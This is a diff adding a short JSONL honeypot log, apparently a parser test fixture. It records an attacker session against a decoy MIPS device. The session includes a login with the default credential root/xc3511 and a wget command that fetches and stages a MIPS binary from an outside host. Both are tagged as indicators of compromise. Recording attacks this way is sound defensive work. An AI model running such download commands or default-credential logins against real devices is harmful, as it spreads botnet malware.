@@ -1,0 +1,8 @@
+{"t":"2026-12-06T21:14:02.118734512Z","session":"20261206T211402Z-0a1b2c3d4e5f","type":"debut","src":"203.0.113.45","src_port":51234,"decor":"busybox-mips"}
+{"t":"2026-12-06T21:14:03.5Z","session":"20261206T211402Z-0a1b2c3d4e5f","type":"login","utilisateur":"root","mot_de_passe":"xc3511","accepte":true}
+{"t":"2026-12-06T21:14:04Z","session":"20261206T211402Z-0a1b2c3d4e5f","type":"commande","commande":"enable","reponse":""}
+{"t":"2026-12-06T21:14:05Z","session":"20261206T211402Z-0a1b2c3d4e5f","type":"commande","commande":"cd /tmp; wget http://198.51.100.7:8080/bins/x.mips; chmod 777 x.mips","reponse":"Connecting to 198.51.100.7:8080","ioc":[{"genre":"url","valeur":"http://198.51.100.7:8080/bins/x.mips","outil":"wget","port":8080},{"genre":"fichier","valeur":"x.mips"}],"evid":"EVID-20261206-a1b2c3d4e5f6"}
+{"t":"2026-12-06T21:14:06Z","session":"20261206T211402Z-0a1b2c3d4e5f","type":"commande","commande":"echo -e '\\x41\\x42'\u0007","reponse":"AB","evid":"EVID-20261206-a1b2c3d4e5f6"}
+ceci n'est pas du JSON
+{"t":"2026-12-06T21:14:07Z","session":"20261206T211402Z-0a1b2c3d4e5f","type":"inconnu"}
+{"t":"2026-12-06T21:14:09Z","session":"20261206T211402Z-0a1b2c3d4e5f","type":"fin","motif":"deconnexion","evid":"EVID-20261206-a1b2c3d4e5f6"}
